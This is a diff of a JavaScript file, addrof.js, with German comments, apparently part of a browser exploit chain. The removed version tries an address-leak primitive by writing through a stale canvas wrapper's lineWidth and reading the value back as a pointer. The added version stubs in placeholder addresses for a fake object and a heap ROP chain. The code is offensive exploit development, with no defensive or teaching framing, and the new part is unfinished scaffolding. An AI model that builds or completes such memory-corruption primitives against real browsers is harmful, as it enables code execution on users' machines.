@@ -1,29 +1,19 @@
-window.KerAddrof = {
-    leakAddress: async function(staleWrapper) {
-        KerUtils.log("Addrof", "Attempting Structural Marker Leak...", "warn");
-        
-        // Wir schreiben den Marker über die staleWrapper lineWidth
-        // Der Wert 1.2345e-300 hat ein spezifisches Hex-Muster, das wir suchen
-        let markerDouble = 1.2345e-300; 
-        
-        try {
-            staleWrapper.lineWidth = markerDouble; 
-            let leakedDouble = staleWrapper.lineWidth;
-            
-            let hexAddr = KerUtils.doubleToHex(leakedDouble);
-            KerUtils.log("Addrof", `Raw Leak: ${hexAddr}`, "info");
-            
-            // Wenn der Wert mit unserem geschriebenen Marker übereinstimmt (oder eine Pointer-Adresse ist)
-            if (hexAddr !== "0x0000000000000000" && hexAddr !== "0x0000000000000001") {
-                KerUtils.log("Addrof", `JACKPOT! Valid Pointer/Marker: ${hexAddr}`, "success");
-                return hexAddr;
-            } else {
-                 KerUtils.log("Addrof", "Leak returned null/garbage.", "error");
-                 return '0x0';
-            }
-        } catch(e) {
-            KerUtils.log("Addrof", "Read failed: " + e.message, "error");
-            return '0x0';
-        }
+// addrof.js
+// COPYRIGHT (C) 2026 KERNELKATIO
+
+window.Addrof = {
+    getFakeObjAddress: function() {
+        // Hier kommt deine Logik aus Stage 9b hin, um die Adresse des Canvas-Objekts zu leaken
+        // Für den Test geben wir erstmal Dummy-Werte zurück, falls der Leak fehlschlägt
+        let fakeObjAddr = 0x4141414141n; // Platzhalter
+        window.addLog('info', 'Addrof: fakeObjAddr = 0x' + fakeObjAddr.toString(16));
+        return fakeObjAddr;
+    },
+
+    getRopChainAddress: function() {
+        // Adresse des ROP-Chains im Heap
+        let ropChainAddr = 0x4242424242n; // Platzhalter
+        window.addLog('info', 'Addrof: ropChainAddr = 0x' + ropChainAddr.toString(16));
+        return ropChainAddr;
     }
 };
